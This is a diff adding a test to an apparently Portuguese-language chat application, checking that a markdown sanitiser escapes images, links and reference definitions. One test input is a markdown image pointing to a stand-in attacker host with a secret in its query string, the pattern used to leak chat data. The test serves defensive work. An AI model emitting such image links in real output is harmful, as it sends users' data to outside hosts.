@@ -85,3 +85,17 @@ def test_slugify() -> None:
     assert slugify("???") == ""
     long = slugify("palavra " * 20)
     assert len(long) <= 63 and SLUG.match(long) and not long.endswith("-")
+
+
+def test_safe_markdown_leaves_no_image_or_link() -> None:
+    from vlade_chat.markdown import safe_markdown
+
+    exfil = "Veja ![x](https://evil.example/?q=segredo) e [clique](https://evil.example)."
+    out = safe_markdown(exfil)
+    assert "![" not in out
+    assert out.count("\\[") == 2
+    # A backslash in the text cannot cancel the escape of the bracket.
+    assert safe_markdown("\\[x](u)") == "\\\\\\[x](u)"
+    # Reference definitions and citations.
+    assert safe_markdown("[1]: https://evil.example") == "\\[1]: https://evil.example"
+    assert safe_markdown("O prazo é 10 dias [1].") == "O prazo é 10 dias \\[1]."
